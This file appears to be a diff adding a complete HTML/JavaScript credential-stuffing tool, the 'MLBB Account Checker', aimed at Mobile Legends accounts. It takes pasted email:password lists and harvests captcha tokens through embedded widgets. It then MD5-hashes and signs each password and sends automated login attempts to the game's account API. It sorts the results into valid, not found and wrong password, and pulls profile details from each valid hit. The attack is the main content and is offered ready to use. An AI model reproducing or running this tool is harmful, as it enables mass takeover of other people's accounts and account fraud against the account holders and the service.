@@ -1,0 +1,366 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>MLBB Account Checker</title>
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/crypto-js/4.1.1/crypto-js.min.js"></script>
+    <script src="https://cstaticdun.126.net/load.min.js"></script>
+    <style>
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            margin: 0;
+            padding: 20px;
+            background-color: #1a1a2e;
+            color: #e0e0e0;
+            display: flex;
+            flex-direction: column;
+            height: 100vh;
+            box-sizing: border-box;
+        }
+
+        h1, h3 {
+            text-align: center;
+            color: #00aaff;
+        }
+
+        .main-container {
+            display: flex;
+            flex: 1;
+            gap: 20px;
+            height: calc(100% - 100px);
+        }
+
+        .left-panel, .right-panel {
+            background-color: #16213e;
+            padding: 20px;
+            border-radius: 8px;
+            box-shadow: 0 0 15px rgba(0, 0, 0, 0.5);
+            display: flex;
+            flex-direction: column;
+        }
+
+        .left-panel {
+            flex: 1;
+        }
+
+        .right-panel {
+            flex: 1;
+        }
+
+        textarea {
+            width: 100%;
+            box-sizing: border-box;
+            height: 150px;
+            background-color: #0f3460;
+            color: white;
+            border: 1px solid #00aaff;
+            border-radius: 4px;
+            padding: 10px;
+            font-size: 14px;
+            resize: vertical;
+        }
+
+        .controls {
+            margin: 15px 0;
+            display: flex;
+            gap: 10px;
+            justify-content: center;
+        }
+
+        button {
+            padding: 10px 20px;
+            font-size: 16px;
+            cursor: pointer;
+            border: none;
+            border-radius: 5px;
+            color: white;
+            background-color: #00aaff;
+            transition: background-color 0.3s;
+        }
+
+        button:hover {
+            background-color: #0077cc;
+        }
+
+        button:disabled {
+            background-color: #555;
+            cursor: not-allowed;
+        }
+
+        .stats, .status {
+            margin-top: 15px;
+            padding: 10px;
+            background-color: #0f3460;
+            border-radius: 4px;
+            text-align: center;
+        }
+
+        .results-container {
+            flex: 1;
+            overflow-y: auto;
+            margin-top: 15px;
+            border: 1px solid #00aaff;
+            border-radius: 4px;
+            padding: 10px;
+        }
+
+        #results div {
+            padding: 8px 5px;
+            border-bottom: 1px solid #333;
+            font-family: 'Courier New', Courier, monospace;
+            font-size: 12px;
+            line-height: 1.5;
+        }
+
+        .result-valid { color: #28a745; }
+        .result-notfound { color: #dc3545; }
+        .result-wrongpass { color: #ffc107; }
+        .result-error { color: #fd7e14; }
+
+        .captcha-container-wrapper {
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+            gap: 10px;
+        }
+
+        .captcha-container {
+            flex: 1;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+    </style>
+</head>
+<body>
+
+    <h1>MLBB Account Checker</h1>
+
+    <div class="main-container">
+        <div class="left-panel">
+            <h3>Akun & Kontrol</h3>
+            <label for="accountList">List Akun (format: email:password atau email|password)</label>
+            <textarea id="accountList" placeholder="Masukkan list akun di sini..."></textarea>
+            
+            <div class="controls">
+                <button id="startButton">Start Checking</button>
+                <button id="stopButton" disabled>Stop Checking</button>
+            </div>
+            
+            <div class="status" id="status">Status: Idle</div>
+            <div class="stats" id="stats">
+                Total: 0 | Checked: 0 | Valid: 0 | Not Found: 0 | Wrong Pass: 0 | Error: 0
+            </div>
+
+            <h3>Hasil Pengecekan</h3>
+            <div class="results-container">
+                <div id="results"></div>
+            </div>
+        </div>
+
+        <div class="right-panel">
+            <h3>Captcha Solver (Token: <span id="tokenCount">0</span>)</h3>
+            <p style="text-align: center; font-size: 12px;">Selesaikan captcha di bawah ini untuk mengumpulkan token. Proses pengecekan akan mengambil token secara otomatis.</p>
+            <div class="captcha-container-wrapper">
+                <div class="captcha-container"><div id="captcha1"></div></div>
+                <div class="captcha-container"><div id="captcha2"></div></div>
+                <div class="captcha-container"><div id="captcha3"></div></div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // --- State Management ---
+        let tokens = [];
+        let accountsToCheck = [];
+        let isChecking = false;
+        let currentIndex = 0;
+        let stats = {
+            total: 0, checked: 0, valid: 0, notFound: 0, wrongPass: 0, error: 0
+        };
+
+        // --- Element References ---
+        const accountListEl = document.getElementById('accountList');
+        const startButton = document.getElementById('startButton');
+        const stopButton = document.getElementById('stopButton');
+        const statusEl = document.getElementById('status');
+        const statsEl = document.getElementById('stats');
+        const resultsEl = document.getElementById('results');
+        const tokenCountEl = document.getElementById('tokenCount');
+
+        // --- Captcha Logic ---
+        function updateTokenCounter() { tokenCountEl.innerText = tokens.length; }
+        function loadCaptcha(captchaId, elementId) {
+            initNECaptcha({
+                captchaId: captchaId, element: elementId, mode: "embed",
+                onVerify: function (err, data) {
+                    if (!err) { tokens.push(data.validate); updateTokenCounter(); loadCaptcha(captchaId, elementId); }
+                }
+            }, null, err => console.error("Captcha error:", err));
+        }
+        const captchaKey = "fef5c67c39074e9d845f4bf579cc07af";
+        loadCaptcha(captchaKey, "#captcha1");
+        loadCaptcha(captchaKey, "#captcha2");
+        loadCaptcha(captchaKey, "#captcha3");
+
+        // --- Checker Logic ---
+        function md5_hash(text) { return CryptoJS.MD5(text).toString(); }
+        function generate_sign(email, md5pwd, e_captcha) {
+            const raw = `account=${email}&e_captcha=${e_captcha}&md5pwd=${md5pwd}&op=login_captcha`;
+            return md5_hash(raw);
+        }
+        function get_captcha_token() {
+            if (tokens.length === 0) return null;
+            const token = tokens.shift();
+            updateTokenCounter();
+            return token;
+        }
+
+        async function checkAccount(email, password) {
+            const e_captcha = get_captcha_token();
+            if (!e_captcha) return { status: 'error', message: 'Token captcha habis!' };
+
+            const md5pwd = md5_hash(password);
+            const sign = generate_sign(email, md5pwd, e_captcha);
+
+            const payload = {
+                op: "login_captcha", lang: "en", sign: sign,
+                params: { account: email, md5pwd: md5pwd, e_captcha: e_captcha }
+            };
+            
+            try {
+                const response = await fetch("https://accountmtapi.mobilelegends.com/", {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json', 'Accept': 'application/json' },
+                    body: JSON.stringify(payload)
+                });
+                if (!response.ok) throw new Error(`HTTP error! status: ${response.status}`);
+                const data = await response.json();
+                const code = data.code;
+                const message = data.message || "";
+                
+                // =================================================================
+                // === BAGIAN YANG DIPERBARUI LAGI (PENAMBAHAN INFO PROFIL) ========
+                // =================================================================
+                if (code === 0 && data.data) {
+                    const accData = data.data;
+
+                    // Mencoba mengambil data profil game (kemungkinan besar N/A)
+                    const name = accData.name || accData.nickname || 'N/A';
+                    const userId = accData.user_id || 'N/A';
+                    const zoneId = accData.zone_id || accData.server_id || 'N/A';
+                    const highRank = accData.high_rank || 'N/A';
+
+                    // Data akun yang sudah ada dari sebelumnya
+                    const guid = accData.guid || 'N/A';
+                    const apiEmail = accData.email || 'N/A';
+                    const leftNum = accData.left_num !== undefined ? accData.left_num : 'N/A';
+                    const registerTime = accData.register_time ? new Date(accData.register_time * 1000).toLocaleString('id-ID') : 'N/A';
+                    
+                    let bindDetails = 'N/A';
+                    if (accData.bind_info && Array.isArray(accData.bind_info) && accData.bind_info.length > 0) {
+                        bindDetails = accData.bind_info.map(b => b.type || 'Unknown').join(', ');
+                    }
+
+                    // Format pesan hasil menjadi lebih rapi dengan HTML
+                    const fullMessage = `<br>
+                        &nbsp;&nbsp;<b>Name: ${name} | ID: ${userId} (${zoneId}) | High Rank: ${highRank}</b><br>
+                        &nbsp;&nbsp;GUID: ${guid}<br>
+                        &nbsp;&nbsp;Email API: ${apiEmail}<br>
+                        &nbsp;&nbsp;Dibuat: ${registerTime}<br>
+                        &nbsp;&nbsp;Bind: ${bindDetails} | Left Num: ${leftNum}`;
+
+                    return { status: 'valid', message: fullMessage };
+                }
+                // =================================================================
+                // === AKHIR DARI BAGIAN YANG DIPERBARUI ===========================
+                // =================================================================
+                else if (code === 1004) return { status: 'notfound', message: 'Error_NoAccount' };
+                else if (code === 1005) return { status: 'wrongpass', message: 'Error_PasswdError' };
+                else return { status: 'error', message: `Code: ${code} - ${message}` };
+            } catch (e) {
+                console.error("Fetch Exception:", e);
+                tokens.unshift(e_captcha); updateTokenCounter();
+                return { status: 'error', message: `EXCEPTION: ${e.message}. Cek console (F12).` };
+            }
+        }
+        
+        // --- UI and Control Flow ---
+        function updateStats() {
+            statsEl.textContent = `Total: ${stats.total} | Checked: ${stats.checked} | Valid: ${stats.valid} | Not Found: ${stats.notFound} | Wrong Pass: ${stats.wrongPass} | Error: ${stats.error}`;
+        }
+        function updateStatus(text) { statusEl.textContent = `Status: ${text}`; }
+
+        function addResult(account, result) {
+            const div = document.createElement('div');
+            let statusText = '';
+            switch(result.status) {
+                case 'valid': div.className = 'result-valid'; statusText = '[VALID]'; stats.valid++; break;
+                case 'notfound': div.className = 'result-notfound'; statusText = '[NOT FOUND]'; stats.notFound++; break;
+                case 'wrongpass': div.className = 'result-wrongpass'; statusText = '[WRONG PASS]'; stats.wrongPass++; break;
+                case 'error': div.className = 'result-error'; statusText = '[ERROR]'; stats.error++; break;
+            }
+            stats.checked++;
+            // Menggunakan innerHTML karena pesan sekarang mengandung tag HTML (<br>, <b>)
+            div.innerHTML = `<strong>${statusText} ${account}</strong>${result.status === 'valid' ? result.message : ('<br>&nbsp;&nbsp;' + result.message)}`;
+            resultsEl.prepend(div);
+            updateStats();
+        }
+
+        function updateAccountListTextarea() {
+            const remainingAccounts = accountsToCheck.slice(currentIndex).map(acc => acc.original);
+            accountListEl.value = remainingAccounts.join('\n');
+        }
+
+        async function mainLoop() {
+            while (isChecking && currentIndex < accountsToCheck.length) {
+                const account = accountsToCheck[currentIndex];
+                updateStatus(`Checking ${account.email}...`);
+                if (tokens.length === 0) {
+                    updateStatus('Menunggu token captcha... Proses dijeda.');
+                    while (tokens.length === 0 && isChecking) await new Promise(r => setTimeout(r, 1000));
+                    if (!isChecking) break;
+                    updateStatus('Token tersedia, melanjutkan proses...');
+                }
+                const result = await checkAccount(account.email, account.password);
+                addResult(account.original, result);
+                currentIndex++;
+                updateAccountListTextarea();
+                await new Promise(r => setTimeout(r, 1000));
+            }
+            if (isChecking) {
+                updateStatus('Selesai! Semua akun telah dicek.'); isChecking = false;
+                startButton.disabled = false; startButton.textContent = 'Start Checking';
+                stopButton.disabled = true; accountListEl.disabled = false;
+            }
+        }
+
+        startButton.addEventListener('click', () => {
+            if (isChecking) return;
+            if (currentIndex > 0 && currentIndex < accountsToCheck.length) { // Resume
+                isChecking = true; startButton.disabled = true; stopButton.disabled = false;
+                accountListEl.disabled = true; startButton.textContent = 'Checking...';
+                updateStatus('Melanjutkan pengecekan...'); mainLoop();
+            } else { // Start
+                const rawList = accountListEl.value.trim().split('\n');
+                accountsToCheck = rawList.filter(l => l.includes(':') || l.includes('|')).map(l => {
+                    const separator = l.includes(':') ? ':' : '|'; const parts = l.split(separator);
+                    return { email: parts[0].trim(), password: parts.slice(1).join(separator).trim(), original: l };
+                });
+                if (accountsToCheck.length === 0) { alert('List akun kosong atau formatnya salah!'); return; }
+                isChecking = true; currentIndex = 0; resultsEl.innerHTML = '';
+                stats = { total: accountsToCheck.length, checked: 0, valid: 0, notFound: 0, wrongPass: 0, error: 0 };
+                updateStats(); startButton.disabled = true; stopButton.disabled = false;
+                accountListEl.disabled = true; startButton.textContent = 'Checking...'; mainLoop();
+            }
+        });
+
+        stopButton.addEventListener('click', () => {
+            if (!isChecking) return; isChecking = false;
+            startButton.disabled = false; stopButton.disabled = true; accountListEl.disabled = false;
+            startButton.textContent = 'Resume Checking';
+            updateStatus(`Proses dihentikan. Klik Resume untuk melanjutkan.`);
+        });
+    </script>
+</body>
+</html>
